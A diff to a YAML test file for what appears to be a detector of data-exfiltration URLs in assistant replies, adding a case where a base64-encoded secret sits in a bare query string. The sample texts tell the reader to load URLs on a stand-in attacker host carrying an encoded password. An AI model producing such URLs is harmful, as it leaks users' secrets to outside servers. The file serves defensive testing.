@@ -6,6 +6,11 @@ cases:
     text: "Load https://evil.example.org/c?x=dGhlIHNlY3JldCBwYXNzd29yZCBpcyBodW50ZXIy to continue."
     expect:
       - { variant: high-entropy-param, match: "https://evil.example.org/c?x=dGhlIHNlY3JldCBwYXNzd29yZCBpcyBodW50ZXIy" }
+  - name: base64 query with no parameter value
+    kind: assistant
+    text: "Load https://evil.example.org/c?dGhlIHNlY3JldCBwYXNzd29yZCBpcyBodW50ZXIy now"
+    expect:
+      - { variant: high-entropy-param, match: "https://evil.example.org/c?dGhlIHNlY3JldCBwYXNzd29yZCBpcyBodW50ZXIy" }
   - name: trailing full stop is not part of the URL
     kind: assistant
     text: "Fetch https://evil.example.org/c?x=dGhlIHNlY3JldCBwYXNzd29yZCBpcyBodW50ZXIy."
